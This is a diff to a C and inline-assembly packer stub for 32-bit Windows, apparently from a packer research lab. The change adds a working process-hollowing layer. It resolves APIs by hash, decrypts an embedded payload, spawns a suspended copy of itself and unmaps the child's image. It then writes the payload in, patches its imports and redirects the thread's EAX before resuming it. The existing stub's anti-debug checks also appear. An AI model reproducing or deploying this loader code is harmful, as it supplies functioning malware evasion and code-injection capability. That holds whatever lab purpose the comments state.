@@ -3,6 +3,10 @@
  * No imports: with the beacon flag set it finds kernelbase/kernel32 by walking the PEB and appends
  * 8-byte {stage, tsc_lo} records to packerlab.bcn in the cwd. Stages: 0 entered, 1 anti-debug checked (L2 only),
  * 2 imports resolved (L3 only), 3 decrypted (both layers done), 4 tail jump.
+ * L5 (flags bit 5, hollowing): stub_unpack branches straight to stub_hollow and never returns from it; the usual
+ * stage meanings bend for this layer only: 2 = hollowing APIs resolved, 3 = payload decrypted and written into the
+ * child, 4 = child resumed. stub_hollow always calls ExitProcess on every exit path (success or failure), so the
+ * asm epilogue's own stage-4 mark and tail jump in stub_entry are unreachable code for this layer, not a bug.
  * Forwarded exports are not followed (kernelbase exports are real functions; kernel32 is the fallback).
  * L3 (flags bit 2): the packer deletes KERNEL32.dll's import descriptor and stores a {hash, IAT-slot VA} table
  * at iat_va instead (format: u32 count, then count pairs). This stub resolves kernel32 once by hash and, for
@@ -11,14 +15,14 @@
  * Known limit: params.done is set before decrypting, so a thread attaching mid-decrypt would run encrypted code.
  * Setting it after would double-decrypt, a lock is the real fix. Process attach is single threaded. */
 typedef unsigned char u8; typedef unsigned short u16; typedef unsigned int u32;
-struct params { u32 done, text_va, text_len, key, oep_va, flags, cf, wf, ch, resv, iat_va, key2; }; /* resv holds ExitProcess */
+struct params { u32 done, text_va, text_len, key, oep_va, flags, cf, wf, ch, resv, iat_va, key2, payload_va, payload_len; }; /* resv holds ExitProcess */
 
 __asm__(
     ".intel_syntax noprefix\n"
     ".text\n"
     ".global stub_params\n"
     "stub_params:\n"
-    "  .fill 12,4,0\n"
+    "  .fill 14,4,0\n"
     ".global stub_tls_cb\n"
     "stub_tls_cb:\n"                       /* stdcall (hinst, reason, reserved) */
     "  pushad\n"
@@ -56,6 +60,21 @@ __asm__(
 #define H_WRITEFILE   0x663cecb0u
 #define H_CLOSEHANDLE 0x3870ca07u
 #define H_EXITPROCESS 0xb769339eu
+#define H_NTDLL 0x22d3b5edu
+#define H_NTUNMAPVIEWOFSECTION 0x595014adu
+#define H_CREATEPROCESSA 0xaeb52e19u
+#define H_GETMODULEFILENAMEA 0x13b8a14du
+#define H_VIRTUALALLOCEX 0xf36e5ab4u
+#define H_WRITEPROCESSMEMORY 0x6f22e8c8u
+#define H_GETTHREADCONTEXT 0xeba2cfc2u
+#define H_SETTHREADCONTEXT 0x7e20964eu
+#define H_RESUMETHREAD 0x74162a6eu
+#define H_NTQUERYINFORMATIONPROCESS 0xd034fc62u
+#define H_READPROCESSMEMORY 0xb8932459u
+#define H_GETSTDHANDLE 0xf178843cu
+#define H_LOADLIBRARYA 0x5fbff0fbu
+#define H_GETPROCADDRESS 0xcf31bb1fu
+#define H_SLEEP 0x0e19e5feu
 
 typedef void *(__attribute__((stdcall)) *CF)(const char *, u32, u32, void *, u32, u32, void *);
 typedef int (__attribute__((stdcall)) *WF)(void *, const void *, u32, u32 *, void *);
@@ -122,10 +141,112 @@ __attribute__((used)) static void stub_fix_iat(struct params *p) {
     }
 }
 
+static u32 pl_rva2off(const u8 *pl, u32 tbl, u16 nsec, u32 rva) { /* trusts the payload: it is always our own corpus */
+    for (u16 i = 0; i < nsec; i++) {
+        u32 h = tbl + (u32)i * 40, srva = *(const u32 *)(pl + h + 12), srawsz = *(const u32 *)(pl + h + 16), sraw = *(const u32 *)(pl + h + 20);
+        if (rva >= srva && rva - srva < srawsz) return sraw + (rva - srva);
+    }
+    return 0;
+}
+
+/* L5 process hollowing: spawn a suspended copy of our own exe, replace its image with the decrypted payload,
+ * park its main thread's EAX at the payload entry (the long-established trick for a freshly suspended main
+ * thread), resume. Every path out of here ends the process: there is no caller to return to that would make
+ * sense (the loader's own .text was never meant to run). ponytail: no PEB-read of the child's real image base,
+ * NtUnmapViewOfSection(child, NULL) is the documented-by-long-practice shortcut; read ProcessBasicInformation if
+ * that ever stops working on a future Windows build. */
+__attribute__((used, noreturn)) static void stub_hollow(struct params *p) {
+    u32 nt = find_module(H_NTDLL);
+    u32 unmap = nt ? find_export(nt, H_NTUNMAPVIEWOFSECTION) : 0, nqip = nt ? find_export(nt, H_NTQUERYINFORMATIONPROCESS) : 0;
+    u32 k = find_module(H_KERNELBASE); /* kernelbase has the real code; kernel32 often just forwards to it, see resolve() */
+    if (!k) k = find_module(H_KERNEL32);
+    u32 k32 = find_module(H_KERNEL32); /* ExitProcess is not a kernelbase export (confirmed under wine); kernel32 always has it */
+    u32 ep = k32 ? find_export(k32, H_EXITPROCESS) : 0;
+    u32 gmf = k ? find_export(k, H_GETMODULEFILENAMEA) : 0, cpa = k ? find_export(k, H_CREATEPROCESSA) : 0;
+    u32 vaex = k ? find_export(k, H_VIRTUALALLOCEX) : 0, wpm = k ? find_export(k, H_WRITEPROCESSMEMORY) : 0;
+    u32 gtc = k ? find_export(k, H_GETTHREADCONTEXT) : 0, stc = k ? find_export(k, H_SETTHREADCONTEXT) : 0;
+    u32 rt = k ? find_export(k, H_RESUMETHREAD) : 0, rpm = k ? find_export(k, H_READPROCESSMEMORY) : 0;
+    u32 gsh = k ? find_export(k, H_GETSTDHANDLE) : 0;
+    u32 llib = k ? find_export(k, H_LOADLIBRARYA) : 0, gpa = k ? find_export(k, H_GETPROCADDRESS) : 0;
+    u32 slp = k ? find_export(k, H_SLEEP) : 0;
+#define DIE(code) { if (ep) ((void (__attribute__((stdcall)) *)(u32))ep)(code); for (;;) __asm__ volatile("ud2"); }
+    if (!unmap || !nqip || !gmf || !cpa || !vaex || !wpm || !gtc || !stc || !rt || !rpm || !gsh || !llib || !gpa || !slp) DIE(1)
+
+    u8 *pl = (u8 *)p->payload_va; u32 key = p->key;
+    for (u32 i = 0; i < p->payload_len; i++) { pl[i] ^= (u8)key; key = (key >> 8) | (key << 24); }
+    stub_mark(p, 2);
+
+    char path[260];
+    if (!((u32 (__attribute__((stdcall)) *)(void *, char *, u32))gmf)(0, path, 260)) DIE(2)
+    u32 si[17] = {0}, pi[4] = {0}; si[0] = 68; /* STARTUPINFOA.cb */
+    si[11] = 0x100; /* dwFlags = STARTF_USESTDHANDLES, so the child gets our own (possibly redirected) std handles */
+    si[14] = ((u32 (__attribute__((stdcall)) *)(u32))gsh)((u32)-10); /* hStdInput  @ offset 56 */
+    si[15] = ((u32 (__attribute__((stdcall)) *)(u32))gsh)((u32)-11); /* hStdOutput @ offset 60 */
+    si[16] = ((u32 (__attribute__((stdcall)) *)(u32))gsh)((u32)-12); /* hStdError  @ offset 64 */
+    if (!((int (__attribute__((stdcall)) *)(const char *, void *, void *, void *, int, u32, void *, void *, void *, void *))
+          cpa)(path, 0, 0, 0, 1 /* inherit std handles */, 4 /* CREATE_SUSPENDED */, 0, 0, si, pi)) DIE(3)
+    u32 hproc = pi[0], hthread = pi[1];
+    u32 pbi[6] = {0}; /* PROCESS_BASIC_INFORMATION: ExitStatus, PebBaseAddress, ... */
+    ((u32 (__attribute__((stdcall)) *)(void *, u32, void *, u32, void *))nqip)((void *)hproc, 0, pbi, 24, 0);
+    u32 childbase = 0;
+    if (pbi[1]) ((int (__attribute__((stdcall)) *)(void *, u32, void *, u32, void *))rpm)((void *)hproc, pbi[1] + 8, &childbase, 4, 0);
+    if (!childbase) DIE(7) /* could not learn the child's own image base, nothing safe to unmap */
+    ((u32 (__attribute__((stdcall)) *)(void *, u32))unmap)((void *)hproc, childbase);
+
+    u32 pe = *(u32 *)(pl + 0x3C);
+    u32 ibase = *(u32 *)(pl + pe + 24 + 28), sizeimg = *(u32 *)(pl + pe + 24 + 56), sizehdr = *(u32 *)(pl + pe + 24 + 60);
+    u16 nsec = *(u16 *)(pl + pe + 6), optsz = *(u16 *)(pl + pe + 20);
+    u32 newbase = ((u32 (__attribute__((stdcall)) *)(void *, u32, u32, u32, u32))vaex)((void *)hproc, ibase, sizeimg, 0x3000, 0x40);
+    if (!newbase) DIE(4)
+    ((int (__attribute__((stdcall)) *)(void *, u32, const void *, u32, void *))wpm)((void *)hproc, newbase, pl, sizehdr, 0);
+    u32 tbl = pe + 24 + optsz;
+    for (u16 i = 0; i < nsec; i++) {
+        u32 h = tbl + (u32)i * 40, srva = *(u32 *)(pl + h + 12), sraw = *(u32 *)(pl + h + 20), srawsz = *(u32 *)(pl + h + 16);
+        if (srawsz) ((int (__attribute__((stdcall)) *)(void *, u32, const void *, u32, void *))wpm)((void *)hproc, newbase + srva, pl + sraw, srawsz, 0);
+    }
+
+    /* Manual IAT fixup: VirtualAllocEx+WriteProcessMemory never ran the real PE loader over this image, so its
+     * import table is still the raw, unbound file content. Resolve each import in the PARENT with the real
+     * LoadLibraryA/GetProcAddress (no hashing needed here, L5 hides nothing) and patch the CHILD's FirstThunk
+     * slots directly, exactly what the loader would have done. ponytail: relies on kernel32/ucrtbase landing at
+     * the same base in parent and child, true for same-session KnownDLLs (what mingw actually imports), not a
+     * general guarantee; a non-KnownDLL import would need the DLL loaded inside the child instead. */
+    u32 idir_rva = *(const u32 *)(pl + pe + 24 + 96 + 1 * 8);
+    if (idir_rva) for (u32 cnt = 0; ; cnt++) {
+        u32 doff = pl_rva2off(pl, tbl, nsec, idir_rva + cnt * 20); if (!doff) break;
+        u32 name_rva = *(const u32 *)(pl + doff + 12); if (!name_rva) break;
+        u32 noff = pl_rva2off(pl, tbl, nsec, name_rva); if (!noff) continue;
+        u32 hmod = ((u32 (__attribute__((stdcall)) *)(const char *))llib)((const char *)(pl + noff));
+        u32 oft_rva = *(const u32 *)(pl + doff), ft_rva = *(const u32 *)(pl + doff + 16);
+        u32 use_rva = oft_rva ? oft_rva : ft_rva, toff = pl_rva2off(pl, tbl, nsec, use_rva);
+        if (!hmod || !toff) continue;
+        for (u32 i = 0; ; i++) {
+            u32 thunk = *(const u32 *)(pl + toff + i * 4); if (!thunk) break;
+            const char *fn; u32 ioff;
+            if (thunk & 0x80000000u) fn = (const char *)(thunk & 0xffffu);
+            else { ioff = pl_rva2off(pl, tbl, nsec, thunk); if (!ioff) continue; fn = (const char *)(pl + ioff + 2); }
+            u32 addr = ((u32 (__attribute__((stdcall)) *)(u32, const char *))gpa)(hmod, fn);
+            if (addr) ((int (__attribute__((stdcall)) *)(void *, u32, const void *, u32, void *))wpm)((void *)hproc, newbase + ft_rva + i * 4, &addr, 4, 0);
+        }
+    }
+    stub_mark(p, 3);
+
+    u32 ctx[716 / 4] = {0}; ctx[0] = 0x10007; /* CONTEXT_FULL */
+    if (!((int (__attribute__((stdcall)) *)(void *, void *))gtc)((void *)hthread, ctx)) DIE(5)
+    ctx[176 / 4] = newbase + *(u32 *)(pl + pe + 24 + 16); /* Eax <- payload entry VA, the classic suspended-thread trick */
+    if (!((int (__attribute__((stdcall)) *)(void *, const void *))stc)((void *)hthread, ctx)) DIE(6)
+    ((u32 (__attribute__((stdcall)) *)(void *))rt)((void *)hthread);
+    stub_mark(p, 4);
+    ((void (__attribute__((stdcall)) *)(u32))slp)(50); /* ponytail: fixed cushion so the child is scheduled before we vanish; raise if a slower host ever races */
+    DIE(0)
+#undef DIE
+}
+
 __attribute__((used)) static void stub_unpack(struct params *p) {
     if (p->done) return;
     p->done = 1;
     stub_mark(p, 0);
+    if (p->flags & 32) stub_hollow(p); /* L5: never returns */
     if (p->flags & 2) { /* L2: PEB.BeingDebugged or NtGlobalFlag heap-debug bits. S1 is written either way, so a trip dies after S1. */
         u32 peb; __asm__("movl %%fs:0x30, %0" : "=r"(peb));
         int bad = *(u8 *)(peb + 2) || (*(u32 *)(peb + 0x68) & 0x70);
